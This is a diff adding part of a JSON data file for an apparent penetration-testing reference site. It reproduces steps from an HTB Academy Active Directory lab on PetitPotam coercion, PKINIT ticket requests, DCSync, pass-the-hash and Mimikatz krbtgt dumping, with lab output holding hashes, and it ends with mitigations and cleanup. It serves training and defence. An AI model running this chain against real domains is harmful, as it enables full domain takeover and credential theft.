+       "code": ".\\PetitPotam.exe <ATTACKER_IP> <DOMAIN_CONTROLLER_IP>"
+      },
+      {
+       "lang": "powershell",
+       "code": "misc::efs /server:<DOMAIN_CONTROLLER_IP> /connect:<ATTACKER_IP>"
+      },
+      {
+       "lang": "powershell",
+       "code": "Invoke-PetitPotam.ps1 -Target <DOMAIN_CONTROLLER_IP> -CaptureServer <ATTACKER_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "purpose": "trigger the same MS-EFSRPC coercion from a Windows host when Python is not an option. The first is the compiled executable, the second is Mimikatz's EFS module (run from a `mimikatz` prompt), the third is the PowerShell implementation.",
+      "prereqs": "Step 13's relay must already be listening — all three triggers produce the same authentication, so the relay target does not change.",
+      "lookFor": "",
+      "success": "the relay in Terminal 1 logs `Authenticating... SUCCEED` and prints the certificate, exactly as in the relay result above.",
+      "decision": "",
+      "next": "the relay result, then Step 16.",
+      "mistake": "running a trigger before the relay is up. The DC authenticates to nothing, and the coercion looks like it failed.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-16",
+     "n": "16",
+     "title": "Request the DC's TGT from the certificate",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "python3 /opt/PKINITtools/gettgtpkinit.py <DOMAIN>/<DC_HOSTNAME>\\$ -pfx-base64 <BASE64_BLOB> dc01.ccache"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "2022-04-05 15:56:33,362 minikerberos INFO     Requesting TGT\n2022-04-05 15:56:33,395 minikerberos INFO     AS-REP encryption key (you might need this later):\n2022-04-05 15:56:33,396 minikerberos INFO     70f805f9c91ca91836b670447facb099b4b2b7cd5b762386b3369aa16d912275\n2022-04-05 15:56:33,401 minikerberos INFO     Saved TGT to file"
+      }
+     ],
+     "fields": {
+      "purpose": "use PKINIT with the issued certificate to obtain a TGT for the DC machine account.",
+      "prereqs": "the full base64 certificate from the relay output; PKINITtools present at `/opt/PKINITtools`.",
+      "lookFor": "the AS-REP encryption key and `Saved TGT to file`.",
+      "success": "`Saved TGT to file` → keep the **AS-REP encryption key**; Step 20 needs it to decrypt the U2U ticket.",
+      "decision": "",
+      "next": "Step 17.",
+      "mistake": "losing the AS-REP key. It is not in the ccache and cannot be recovered later.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-17",
+     "n": "17",
+     "title": "Load the TGT and confirm it",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "export KRB5CCNAME=dc01.ccache"
+      },
+      {
+       "lang": "bash",
+       "code": "klist"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "Ticket cache: FILE:dc01.ccache\nDefault principal: ACADEMY-EA-DC01$@INLANEFREIGHT.LOCAL\n\nValid starting       Expires              Service principal\n04/05/2022 15:56:34  04/06/2022 01:56:34  krbtgt/INLANEFREIGHT.LOCAL@INLANEFREIGHT.LOCAL"
+      }
+     ],
+     "fields": {
+      "purpose": "point Kerberos tooling at the new cache, then prove it holds a `krbtgt` ticket.",
+      "lookFor": "the cache path and a `krbtgt/` service principal.",
+      "success": "a `krbtgt` line → the TGT is usable for Step 18.",
+      "decision": "",
+      "next": "Step 18.",
+      "mistake": "setting `KRB5CCNAME` in one terminal and running the next command in another. The export is per shell.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-18",
+     "n": "18",
+     "title": "DCSync with the DC's ticket",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "secretsdump.py -just-dc-user <DOMAIN_PART1>/administrator -k -no-pass \"<DC_HOSTNAME>$\"@<DC_HOSTNAME>.<DOMAIN>"
+      },
+      {
+       "lang": "bash",
+       "code": "secretsdump.py -just-dc-user <DOMAIN_PART1>/administrator -k -no-pass <DC_HOSTNAME>.<DOMAIN>"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[*] Dumping Domain Credentials (domain\\uid:rid:lmhash:nthash)\n[*] Using the DRSUAPI method to get NTDS.DIT secrets\ninlanefreight.local\\administrator:500:aad3b435b51404eeaad3b435b51404ee:88ad09182de639ccc6579eb0849751cf:::\n[*] Kerberos keys grabbed\n[*] Cleaning up..."
+      }
+     ],
+     "fields": {
+      "purpose": "use the DC's own TGT to replicate the Administrator hash over DRSUAPI.",
+      "prereqs": "Step 17 exported `KRB5CCNAME`; clock within Kerberos skew of the DC. Kali ships the tool as `impacket-secretsdump` (package `impacket`) — the legacy `secretsdump.py` name only exists in a source checkout; use `impacket-secretsdump` with the same arguments.",
+      "lookFor": "the DRSUAPI line and the `administrator:500:` entry.",
+      "success": "the hash appears → Step 19 proves it, or Step 20 recovers the machine account's own NT hash.",
+      "failure": "`KRB_AP_ERR_SKEW` → sync the clock before blaming the ticket. The source also shows the shorter form, which reads the username from the ccache:",
+      "decision": "",
+      "next": "Step 19.",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-19",
+     "n": "19",
+     "title": "Prove admin access with the recovered hash",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc smb <DOMAIN_CONTROLLER_IP> -u administrator -H <NTHASH>\n# legacy spelling, same arguments — CrackMapExec is deprecated\ncrackmapexec smb <DOMAIN_CONTROLLER_IP> -u administrator -H <NTHASH>"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "SMB         172.16.5.5      445    ACADEMY-EA-DC01  [*] Windows 10.0 Build 17763 x64 (name:ACADEMY-EA-DC01) (domain:INLANEFREIGHT.LOCAL) (signing:True) (SMBv1:False)\nSMB         172.16.5.5      445    ACADEMY-EA-DC01  [+] INLANEFREIGHT.LOCAL\\administrator 88ad09182de639ccc6579eb0849751cf (Pwn3d!)"
+      }
+     ],
+     "fields": {
+      "purpose": "confirm the recovered hash grants administrative access to the DC.",
+      "prereqs": "`nxc` (NetExec, `pipx install netexec`) is the maintained successor to CrackMapExec and takes the same arguments; both binaries are present here, and `nxc` is the one the rest of this site uses.",
+      "lookFor": "`(Pwn3d!)` on the success line.",
+      "success": "`(Pwn3d!)` → you have administrative execution rights on the DC. Capture proof and document.",
+      "decision": "",
+      "next": "proof on each machine, then the report.",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-20",
+     "n": "20",
+     "title": "Alternative: recover the DC's NT hash over U2U",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "python /opt/PKINITtools/getnthash.py -key <ASREP_KEY> <DOMAIN>/<DC_HOSTNAME>$"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[*] Using TGT from cache\n[*] Requesting ticket to self with PAC\nRecovered NT Hash\n313b6f423cd1ee07e91315b4919fb4ba"
+      }
+     ],
+     "fields": {
+      "purpose": "instead of DCSync, submit a TGS request to yourself with the PAC containing the target's NT hash, and decrypt it with the AS-REP key from Step 16.",
+      "prereqs": "the TGT from Step 16 is still in cache and the AS-REP key is recorded.",
+      "lookFor": "`Recovered NT Hash` and a 32-hex value.",
+      "success": "the hash is the DC machine account's NT hash → usable in Step 21 or for pass-the-hash.",
+      "failure": "`Using TGT from cache` never appears → `KRB5CCNAME` is not set in this shell (Step 17). A decryption error → wrong AS-REP key.",
+      "decision": "",
+      "next": "Step 21.",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-21",
+     "n": "21",
+     "title": "Alternative: DCSync with the recovered NT hash",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "secretsdump.py -just-dc-user <DOMAIN_PART1>/administrator \"<DC_HOSTNAME>$\"@<DOMAIN_CONTROLLER_IP> -hashes aad3c435b514a4eeaad3b935b51304fe:<NTHASH>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "purpose": "authenticate as the machine account with its NT hash and replicate the Administrator hash.",
+      "prereqs": "the NT hash from Step 20; the LM half of `-hashes` is the placeholder the source prints. As in Step 18, `impacket-secretsdump` is the executable name on Kali/Debian.",
+      "lookFor": "the same `administrator:500:` entry as Step 18.",
+      "success": "identical result to Step 18 — this is a branch, not an additional requirement. Run one or the other, then Step 19.",
+      "decision": "",
+      "next": "Step 19.",
+      "mistake": "copying the source's LM prefix verbatim with a different NT hash. Pair the LM placeholder with the NT hash you actually recovered.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-22",
+     "n": "22",
+     "title": "Alternative: Windows path — request and import the TGT with Rubeus",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "windows",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "powershell",
+       "code": ".\\Rubeus.exe asktgt /user:<DC_HOSTNAME>$ /certificate:<BASE64_BLOB> /ptt"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[*] Action: Ask TGT\n[*] Using PKINIT with etype rc4_hmac and subject: CN=ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL\n[+] TGT request successful!\n[*] Ticket successfully imported!\n\n  ServiceName              :  krbtgt/INLANEFREIGHT.LOCAL\n  UserName                 :  ACADEMY-EA-DC01$\n  Flags                    :  name_canonicalize, pre_authent, initial, renewable, forwardable\n  KeyType                  :  rc4_hmac"
+      }
+     ],
+     "fields": {
+      "purpose": "on a Windows attack host, do Steps 16–17 in one command: PKINIT for the TGT and import it into the current logon session.",
+      "prereqs": "a Windows host with Rubeus and the base64 certificate copied over. The source uses the MS01 attack host.",
+      "lookFor": "`TGT request successful!`, the ticket summary, and `Ticket successfully imported!`.",
+      "success": "`Ticket successfully imported!` → the ticket is in memory; confirm with Step 23's `klist`.",
+      "decision": "",
+      "next": "Step 23.",
+      "mistake": "using the user's base64 certificate instead of the DC machine account's. The `UserName` line must show the machine account.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-23",
+     "n": "23",
+     "title": "Alternative: Windows path — DCSync krbtgt with Mimikatz",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "windows",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "powershell",
+       "code": "klist"
+      },
+      {
+       "lang": "powershell",
+       "code": "cd .\\mimikatz\\x64\\\n.\\mimikatz.exe"
+      },
+      {
+       "lang": "powershell",
+       "code": "lsadump::dcsync /user:<DOMAIN_PART1>\\krbtgt"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "Cached Tickets: (3)\n\n#0>     Client: ACADEMY-EA-DC01$ @ INLANEFREIGHT.LOCAL\n        Server: krbtgt/INLANEFREIGHT.LOCAL @ INLANEFREIGHT.LOCAL\n        Cache Flags: 0x2 -> DELEGATION\n\n#1>     Client: ACADEMY-EA-DC01$ @ INLANEFREIGHT.LOCAL\n        Server: krbtgt/INLANEFREIGHT.LOCAL @ INLANEFREIGHT.LOCAL\n        Cache Flags: 0x1 -> PRIMARY"
+      },
+      {
+       "lang": "output",
+       "code": "mimikatz # lsadump::dcsync /user:inlanefreight\\krbtgt\n[DC] 'INLANEFREIGHT.LOCAL' will be the domain\n[DC] 'ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL' will be the DC server\n[rpc] AuthnSvc : GSS_NEGOTIATE (9)\n\nSAM Username         : krbtgt\nObject Relative ID   : 502\n\nCredentials:\n  Hash NTLM: 16e26ba33e455a8c338142af8d89ffbc\n    lm  - 0: 4562458c201a97fa19365ce901513c21"
+      }
+     ],
+     "fields": {
+      "purpose": "DCs hold replication rights, so the imported ticket is enough to DCSync. The `krbtgt` hash is Golden Ticket material for persistence.",
+      "lookFor": "`Hash NTLM` under `Credentials:`.",
+      "success": "the `krbtgt` NTLM hash → domain compromise; persistence via Golden Ticket is now possible.",
+      "decision": "",
+      "next": "stop attacking and document.",
+      "mistake": "running this without the imported ticket — Mimikatz then performs the DCSync in your own context and will be denied.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bleeding-edge-mitigations",
+   "title": "Mitigations",
+   "rawTitle": "5. Mitigations",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "Patch CVE-2021-36942 on every affected host.",
+      "Enable Extended Protection for Authentication **and** Require SSL, so Certificate Authority Web Enrollment and Certificate Enrollment Web Service only accept HTTPS.",
+      "Disable NTLM authentication on Domain Controllers.",
+      "Disable NTLM on AD CS servers via Group Policy.",
+      "Disable NTLM for IIS on AD CS servers running Web Enrollment and Certificate Enrollment Web Service."
+     ]
+    },
+    {
+     "type": "quote",
+     "text": "Patching alone is not sufficient. The *Certified Pre-Owned* whitepaper shows that a standard domain user can still attack AD CS through its authenticated APIs, so EPA, NTLM hardening and template permissions have to be reviewed as well."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bleeding-edge-cleanup-and-reporting",
+   "title": "Cleanup and reporting",
+   "rawTitle": "6. Cleanup and reporting",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "Delete the ccache files created by noPac and gettgtpkinit; they are live credentials.",
+      "Remove the computer account noPac created if the delete failed during the run.",
+      "Stop the SMB share and the handler when PrintNightmare is finished.",
+      "Note the certificate issued by the CA and any template weakness you exploited; those are findings, not just steps.",
+      "Record what you changed on the target so the client can revert it."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bleeding-edge-verification-note",
+   "title": "Verification note",
+   "rawTitle": "7. Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands, flags and argument order are reproduced from the HTB *Active Directory Enumeration & Attacks* section “Bleeding Edge Vulnerabilities”. Target-specific values (IP addresses, domain, credentials, hashes, certificate bodies) were replaced with this site's variables; the source's literal values remain visible in the output excerpts. Outputs are labelled **source excerpt** and were not produced on this machine. `impacket-smbserver`, `impacket-ntlmrelayx` and `impacket-rpcdump` exist here and the `secretsdump`/`rpcdump` flag spellings were checked, but no domain was attacked, no payload was executed and no ticket was requested for this page."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 23,
+ "commandCount": 31
+}
